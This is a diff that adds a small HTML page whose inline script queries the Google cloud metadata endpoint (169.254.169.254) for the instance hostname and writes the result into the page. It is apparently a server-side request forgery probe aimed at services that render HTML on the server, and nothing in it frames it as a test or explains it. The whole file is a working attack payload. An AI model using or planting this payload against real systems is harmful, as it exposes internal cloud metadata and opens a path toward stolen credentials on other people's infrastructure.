@@ -1,0 +1,3 @@
+<html><body><p>START</p><script>
+try{var x=new XMLHttpRequest();x.open("GET","http://169.254.169.254/computeMetadata/v1/instance/hostname",false);x.setRequestHeader("Metadata-Flavor","Google");x.send();document.write("<p>META_HOST:"+x.responseText+"</p>");}catch(e){document.write("<p>META_ERR:"+e+"</p>");}
+</script><p>END</p></body></html>
